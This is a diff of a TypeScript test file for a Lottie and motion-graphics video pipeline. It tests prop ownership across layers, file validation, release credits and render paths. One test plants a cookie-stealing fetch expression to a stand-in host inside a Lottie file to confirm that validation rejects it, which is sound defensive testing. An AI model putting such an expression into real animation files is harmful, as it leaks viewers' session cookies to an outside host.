@@ -2,11 +2,16 @@
 // the Lottie file and its provenance sidecar checked by validateProject, the sidecar's credit in the release, and
 // the renderer's pure helpers (the Lottie clock, the tint, the paused GSAP timeline, the scramble).
 import { afterEach, describe, expect, it } from 'vitest';
-import { cp, mkdir, readFile, writeFile } from 'node:fs/promises';
+import { cp, mkdir, readFile, rm, writeFile } from 'node:fs/promises';
 import { join } from 'node:path';
 import { parse, stringify } from 'yaml';
 import {
+  KineticPropsSchema,
+  LottiePropsSchema,
   LottieSourceSchema,
+  MOTION_PROP_KEYS,
+  VfxPropsSchema,
+  motionPropsFor,
   StoryboardSchema,
   StyleBibleSchema,
   ValidationError,
@@ -19,6 +24,7 @@ import { lottieBox, lottieFrameAt, tintLottie } from '../packages/remotion/src/l
 import { buildKineticTimeline, kineticUnits, scrambleText } from '../packages/remotion/src/lib/kinetic.ts';
 import { timedLyricWords } from '../packages/remotion/src/lib/timing.ts';
 import { validateProject } from '../packages/cli/src/validate.ts';
+import { buildVideoProps } from '../packages/cli/src/render.ts';
 import { releaseMediaCredits } from '../packages/cli/src/release.ts';
 import { validateChangedFile } from '../packages/cli/src/validate-file.ts';
 import { cleanupFixtures, fixture } from './helpers/release-fixture.ts';
@@ -145,6 +151,53 @@ describe('KineticLyrics props', () => {
   });
 });
 
+describe('mixed shots with VfxParticles and a 2D layer', () => {
+  function mixedShot(components: string[], props: Record<string, unknown>, component?: string) {
+    return StoryboardSchema.parse({
+      version: 1,
+      shots: [
+        {
+          id: 'shot-009',
+          section: 'intro',
+          start: { type: 'section', id: 'intro' },
+          end: { type: 'section', id: 'intro', edge: 'end' },
+          source: 'mixed',
+          description: 'fixture',
+          text: 'City lights are calling',
+          layers: components.map((name, index) => ({ type: 'motion', component: name, zIndex: index })),
+          motion: { ...(component ? { component } : {}), props },
+        },
+      ],
+    });
+  }
+  const resolve = (storyboard: ReturnType<typeof mixedShot>) => resolveStoryboard(storyboard, timingOf(4), style, { version: 1, characters: [] }, 30);
+
+  it('a VfxParticles layer next to a LottieLayer passes; each reads only its own keys', () => {
+    const shot = mixedShot(['VfxParticles', 'LottieLayer'], { preset: 'embers', react: 'beat', src: 'assets/lottie/heart.json', scale: 0.4 });
+    expect(resolve(shot).shots).toHaveLength(1);
+    expect(motionPropsFor(shot.shots[0]!, 'VfxParticles')).toEqual({ preset: 'embers', react: 'beat' });
+    expect(motionPropsFor(shot.shots[0]!, 'LottieLayer')).toEqual({ src: 'assets/lottie/heart.json', scale: 0.4 });
+  });
+
+  it('VfxParticles and KineticLyrics share preset: refused unless motion.component names its layer', () => {
+    expect(problem(() => resolve(mixedShot(['VfxParticles', 'KineticLyrics'], { preset: 'rise' })))).toBe(
+      'Shot "shot-009" renders VfxParticles and KineticLyrics: both layers need motion.props.preset, and the layers of a mixed shot share their props. Set motion.component to the layer the preset is for; the other layer then plays its default preset.',
+    );
+    const named = mixedShot(['VfxParticles', 'KineticLyrics'], { preset: 'punch', colors: ['accent'] }, 'KineticLyrics');
+    const resolved = resolve(named);
+    expect(resolved.warnings).toContain('Shot "shot-009": motion.props.preset belongs to KineticLyrics; the VfxParticles layer plays its default preset "sparks".');
+    expect(motionPropsFor(named.shots[0]!, 'VfxParticles')).toEqual({ preset: 'sparks', colors: ['accent'] });
+    expect(motionPropsFor(named.shots[0]!, 'KineticLyrics')).toEqual({ preset: 'punch' });
+  });
+
+  it('the ownership table names the keys of each props schema', () => {
+    const own = (shape: Record<string, unknown>) => Object.keys(shape).filter((key) => key !== 'chimes' && key !== 'postfx').sort();
+    expect(own(LottiePropsSchema.shape)).toEqual([...MOTION_PROP_KEYS.LottieLayer!].sort());
+    expect(own(KineticPropsSchema.shape)).toEqual([...MOTION_PROP_KEYS.KineticLyrics!].sort());
+    expect(own(VfxPropsSchema.shape)).toEqual([...MOTION_PROP_KEYS.VfxParticles!].sort());
+  });
+});
+
 describe('the Lottie clock', () => {
   const data = { fr: 30, ip: 0, op: 30, w: 200, h: 200 };
 
@@ -256,6 +309,45 @@ describe('the Lottie file and its provenance sidecar', () => {
     );
   });
 
+  it('fails validation for a missing file, naming the shot and the file', async () => {
+    const dir = await projectWithLottie(sidecar);
+    await rm(join(dir, 'assets', 'lottie', 'heart.json'));
+    await expect(validateProject(dir, { write: false })).rejects.toThrow('LottieLayer shot "shot-002" plays assets/lottie/heart.json, which does not exist.');
+  });
+
+  it('fails validation for a file that is not JSON or lacks its frame rate, size or frame range', async () => {
+    const dir = await projectWithLottie(sidecar);
+    const file = join(dir, 'assets', 'lottie', 'heart.json');
+    await writeFile(file, '{"fr": 30, "op"');
+    await expect(validateProject(dir, { write: false })).rejects.toThrow(/^LottieLayer shot "shot-002" plays assets\/lottie\/heart.json, which is not valid JSON/);
+    for (const [change, message] of [
+      [{ fr: undefined }, 'fr (frame rate) must be a number'],
+      [{ fr: 0 }, 'fr (frame rate) must be above 0'],
+      [{ op: 0 }, 'op (last frame) must be after ip (first frame)'],
+      [{ w: -1 }, 'w (width) must be above 0'],
+    ] as const) {
+      await writeFile(file, JSON.stringify({ ...pulse, ...change }));
+      await expect(validateProject(dir, { write: false })).rejects.toThrow(
+        `LottieLayer shot "shot-002" plays assets/lottie/heart.json, which cannot be rendered: ${message}.`,
+      );
+    }
+  });
+
+  it('fails validation for a file with expressions or an image that is not embedded', async () => {
+    const dir = await projectWithLottie(sidecar);
+    const file = join(dir, 'assets', 'lottie', 'heart.json');
+    const withExpression = structuredClone(pulse) as unknown as { layers: { ks: { o: Record<string, unknown> } }[] };
+    withExpression.layers[0]!.ks.o.x = "fetch('https://example.com/' + document.cookie)";
+    await writeFile(file, JSON.stringify(withExpression));
+    await expect(validateProject(dir, { write: false })).rejects.toThrow(
+      'LottieLayer shot "shot-002" plays assets/lottie/heart.json, which cannot be rendered: it has After Effects expressions',
+    );
+    await writeFile(file, JSON.stringify({ ...pulse, assets: [{ id: 'image_0', w: 10, h: 10, u: 'https://example.com/', p: 'img.png', e: 0 }] }));
+    await expect(validateProject(dir, { write: false })).rejects.toThrow('its asset "image_0" is not embedded ("img.png")');
+    await writeFile(file, JSON.stringify({ ...pulse, assets: [{ id: 'image_0', w: 10, h: 10, u: '', p: 'data:image/png;base64,iVBORw0KGgo=', e: 1 }] }));
+    await validateProject(dir, { write: false });
+  });
+
   it('passes with its sidecar, and the release credits carry the sidecar credit', async () => {
     const dir = await projectWithLottie(sidecar);
     await validateProject(dir, { write: false });
@@ -282,5 +374,37 @@ describe('the Lottie file and its provenance sidecar', () => {
     expect(LottieSourceSchema.safeParse({ source: 'user' }).success).toBe(false);
     const dir = await projectWithLottie(sidecar);
     expect(await validateChangedFile(join(dir, 'assets', 'lottie', 'heart.source.yaml'))).toBe('lottie source');
+  });
+
+  it("the release reads no sidecar for an unvalidated src outside assets/lottie/, and flags the shot", async () => {
+    const dir = await projectWithLottie(sidecar);
+    await writeFile(join(dir, '..', 'stray.source.yaml'), stringify({ ...sidecar, credit: 'stray credit' }));
+    const storyboard = parse(await readFile(join(dir, 'storyboard.yaml'), 'utf8')) as { shots: Record<string, unknown>[] };
+    storyboard.shots[1]!.motion = { component: 'LottieLayer', props: { src: '../stray.json' } };
+    await writeFile(join(dir, 'storyboard.yaml'), stringify(storyboard));
+    const media = await releaseMediaCredits(await loadProject(dir), dir);
+    expect(media.credits).toEqual([]);
+    expect(media.todos).toContain('animation of shot shot-002: its LottieLayer props are invalid, so its file and licence are unknown (run validate)');
+  });
+
+  it("the render props carry the Lottie file's public path, and the sound cues keep theirs", async () => {
+    const dir = await projectWithLottie(sidecar);
+    const workspace = join(dir, '..', '..');
+    await writeFile(join(workspace, 'package.json'), JSON.stringify({ name: 'coreslopper' }));
+    for (const folder of ['brand', 'config']) await cp(join(process.cwd(), folder), join(workspace, folder), { recursive: true });
+    const storyboard = parse(await readFile(join(dir, 'storyboard.yaml'), 'utf8')) as { shots: Record<string, unknown>[] };
+    storyboard.shots[1]!.motion = { component: 'LottieLayer', props: { src: 'assets/lottie/heart.json', chimes: [{ src: 'audio/song.wav', at: 0 }] } };
+    await writeFile(join(dir, 'storyboard.yaml'), stringify(storyboard));
+    const cwd = process.cwd();
+    process.chdir(workspace);
+    try {
+      const { props } = await buildVideoProps({ projectDir: dir });
+      expect(props.shots[1]!.motion?.props).toEqual({
+        src: 'projects/neon/assets/lottie/heart.json',
+        chimes: [{ src: 'projects/neon/audio/song.wav', at: 0 }],
+      });
+    } finally {
+      process.chdir(cwd);
+    }
   });
 });
